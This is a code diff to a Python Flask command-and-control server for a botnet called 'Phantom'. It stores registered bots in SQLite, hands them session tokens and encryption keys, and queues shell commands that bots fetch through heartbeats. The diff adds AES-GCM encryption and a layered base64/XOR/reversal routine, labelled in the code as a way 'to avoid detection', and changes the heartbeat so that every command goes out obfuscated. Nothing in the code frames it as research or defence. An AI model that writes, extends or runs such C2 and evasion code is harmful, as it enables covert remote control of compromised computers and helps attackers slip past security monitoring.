@@ -18,6 +18,8 @@ from datetime import datetime, timedelta
 from typing import Dict, List, Optional
 from flask import Flask, request, jsonify
 from flask_cors import CORS
+from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
+from cryptography.hazmat.backends import default_backend
 
 # Configure logging
 logging.basicConfig(
@@ -58,15 +60,15 @@ class PhantomC2Server:
     def __init__(self):
         self.bots: Dict[str, Bot] = {}
         self.commands: Dict[str, Command] = {}
-        
+
         # Initialize database
         self.init_database()
-        
+
     def init_database(self):
         """Initialize SQLite database"""
         conn = sqlite3.connect('phantom.db')
         cursor = conn.cursor()
-        
+
         cursor.execute('''
             CREATE TABLE IF NOT EXISTS bots (
                 id TEXT PRIMARY KEY,
@@ -80,7 +82,7 @@ class PhantomC2Server:
                 encryption_key TEXT
             )
         ''')
-        
+
         cursor.execute('''
             CREATE TABLE IF NOT EXISTS commands (
                 id TEXT PRIMARY KEY,
@@ -93,32 +95,32 @@ class PhantomC2Server:
                 FOREIGN KEY (bot_id) REFERENCES bots (id)
             )
         ''')
-        
+
         conn.commit()
         conn.close()
-    
+
     def save_bot_to_db(self, bot: Bot):
         """Save bot to database"""
         conn = sqlite3.connect('phantom.db')
         cursor = conn.cursor()
         cursor.execute('''
-            INSERT OR REPLACE INTO bots 
+            INSERT OR REPLACE INTO bots
             (id, ip, hostname, os, username, last_seen, status, session_token, encryption_key)
             VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?)
         ''', (
-            bot.id, bot.ip, bot.hostname, bot.os, bot.username, 
+            bot.id, bot.ip, bot.hostname, bot.os, bot.username,
             bot.last_seen, bot.status, bot.session_token, bot.encryption_key
         ))
         conn.commit()
         conn.close()
-    
+
     def verify_session_token(self, token: str) -> Optional[str]:
         """Verify session token and return bot_id if valid"""
         for bot_id, bot in self.bots.items():
             if bot.session_token == token:
                 return bot_id
         return None
-    
+
     def get_pending_commands(self, bot_id: str) -> List[Command]:
         """Get pending commands for bot"""
         conn = sqlite3.connect('phantom.db')
@@ -127,7 +129,7 @@ class PhantomC2Server:
             'SELECT id, command, args FROM commands WHERE bot_id = ? AND status = "pending"',
             (bot_id,)
         )
-        
+
         commands = []
         for row in cursor.fetchall():
             cmd = Command(
@@ -137,10 +139,10 @@ class PhantomC2Server:
                 args=json.loads(row[2]) if row[2] else []
             )
             commands.append(cmd)
-        
+
         conn.close()
         return commands
-    
+
     def update_command_result(self, command_id: str, result: str, status: str):
         """Update command result in database"""
         conn = sqlite3.connect('phantom.db')
@@ -151,15 +153,15 @@ class PhantomC2Server:
         )
         conn.commit()
         conn.close()
-    
+
     def add_command(self, bot_id: str, command: str, args: List[str] = None) -> str:
         """Add new command to bot"""
         if args is None:
             args = []
-        
+
         command_id = secrets.token_urlsafe(16)
         cmd = Command(command_id, bot_id, command, args)
-        
+
         # Save to database
         conn = sqlite3.connect('phantom.db')
         cursor = conn.cursor()
@@ -167,14 +169,75 @@ class PhantomC2Server:
             INSERT INTO commands (id, bot_id, command, args, timestamp, status, result)
             VALUES (?, ?, ?, ?, ?, ?, ?)
         ''', (
-            command_id, bot_id, command, json.dumps(args), 
+            command_id, bot_id, command, json.dumps(args),
             cmd.timestamp, cmd.status, cmd.result
         ))
         conn.commit()
         conn.close()
-        
+
         self.commands[command_id] = cmd
         return command_id
+
+    def encrypt_data(self, data: str, key: str) -> str:
+        """Encrypt data using AES-256-GCM"""
+        key_bytes = hashlib.sha256(key.encode()).digest()
+        iv = os.urandom(12)
+
+        cipher = Cipher(algorithms.AES(key_bytes), modes.GCM(iv), backend=default_backend())
+        encryptor = cipher.encryptor()
+
+        ciphertext = encryptor.update(data.encode()) + encryptor.finalize()
+        tag = encryptor.tag
+
+        return base64.b64encode(iv + tag + ciphertext).decode()
+
+    def decrypt_data(self, encrypted_data: str, key: str) -> str:
+        """Decrypt data using AES-256-GCM"""
+        key_bytes = hashlib.sha256(key.encode()).digest()
+        data = base64.b64decode(encrypted_data)
+
+        iv = data[:12]
+        tag = data[12:28]
+        ciphertext = data[28:]
+
+        cipher = Cipher(algorithms.AES(key_bytes), modes.GCM(iv, tag), backend=default_backend())
+        decryptor = cipher.decryptor()
+
+        plaintext = decryptor.update(ciphertext) + decryptor.finalize()
+        return plaintext.decode()
+
+    def obfuscate_command(self, command: str) -> str:
+        """Obfuscate command to avoid detection"""
+        # Multiple layers of obfuscation
+        obfuscated = command
+
+        # Layer 1: Base64 encoding
+        obfuscated = base64.b64encode(obfuscated.encode()).decode()
+
+        # Layer 2: XOR with random key
+        xor_key = random.randint(1, 255)
+        obfuscated = ''.join(chr(ord(c) ^ xor_key) for c in obfuscated)
+        obfuscated = chr(xor_key) + obfuscated
+
+        # Layer 3: Reverse string
+        obfuscated = obfuscated[::-1]
+
+        # Layer 4: Final base64 encoding
+        obfuscated = base64.b64encode(obfuscated.encode()).decode()
+
+        return obfuscated
+
+    def deobfuscate_command(self, obfuscated: str) -> str:
+        """Deobfuscate command"""
+        # Reverse the obfuscation process
+        data = base64.b64decode(obfuscated).decode()
+        data = data[::-1]  # Reverse
+
+        xor_key = ord(data[0])
+        data = ''.join(chr(ord(c) ^ xor_key) for c in data[1:])
+
+        command = base64.b64decode(data).decode()
+        return command
 
 # Create server instance
 server = PhantomC2Server()
@@ -184,10 +247,10 @@ def handle_bot_register():
     """Handle bot registration"""
     try:
         data = request.get_json()
-        
+
         bot_id = data.get('bot_id', f"PHANTOM_{secrets.token_urlsafe(8).upper()}")
         bot_info = data.get('bot_info', {})
-        
+
         # Create new bot instance
         bot = Bot(
             bot_id=bot_id,
@@ -196,21 +259,21 @@ def handle_bot_register():
             os=bot_info.get('os', 'Unknown'),
             username=bot_info.get('username', 'Unknown')
         )
-        
+
         # Save to database
         server.save_bot_to_db(bot)
         server.bots[bot_id] = bot
-        
+
         # Return session token and encryption key
         response_data = {
             'session_token': bot.session_token,
             'encryption_key': bot.encryption_key,
             'status': 'registered'
         }
-        
+
         logging.info(f"Bot registered: {bot_id} from {request.remote_addr}")
         return jsonify(response_data)
-        
+
     except Exception as e:
         logging.error(f"Bot registration error: {e}")
         return jsonify({'error': 'Registration failed'}), 500
@@ -221,35 +284,36 @@ def handle_bot_heartbeat():
     try:
         data = request.get_json()
         session_token = data.get('session_token')
-        
+
         bot_id = server.verify_session_token(session_token)
         if not bot_id:
             return jsonify({'error': 'Invalid session token'}), 401
-        
+
         # Update bot status
         if bot_id in server.bots:
             server.bots[bot_id].last_seen = datetime.now()
             server.bots[bot_id].status = 'active'
-        
+
         # Get pending commands
         commands = server.get_pending_commands(bot_id)
-        
-        # Format commands for response
-        command_list = []
+
+        # Obfuscate commands
+        obfuscated_commands = []
         for cmd in commands:
-            command_list.append({
+            obfuscated_cmd = {
                 'id': cmd.id,
-                'command': cmd.command,
-                'args': cmd.args
-            })
-        
+                'command': server.obfuscate_command(cmd.command),
+                'args': [server.obfuscate_command(arg) for arg in cmd.args]
+            }
+            obfuscated_commands.append(obfuscated_cmd)
+
         response_data = {
-            'commands': command_list,
+            'commands': obfuscated_commands,
             'status': 'active'
         }
-        
+
         return jsonify(response_data)
-        
+
     except Exception as e:
         logging.error(f"Heartbeat error: {e}")
         return jsonify({'error': 'Heartbeat failed'}), 500
@@ -260,21 +324,21 @@ def handle_command_result():
     try:
         data = request.get_json()
         session_token = data.get('session_token')
-        
+
         bot_id = server.verify_session_token(session_token)
         if not bot_id:
             return jsonify({'error': 'Invalid session token'}), 401
-        
+
         command_id = data.get('command_id')
         result = data.get('result', '')
         status = data.get('status', 'completed')
-        
+
         # Update command in database
         server.update_command_result(command_id, result, status)
-        
+
         logging.info(f"Command result received: {command_id} from {bot_id}")
         return jsonify({'status': 'received'})
-        
+
     except Exception as e:
         logging.error(f"Command result error: {e}")
         return jsonify({'error': 'Result processing failed'}), 500
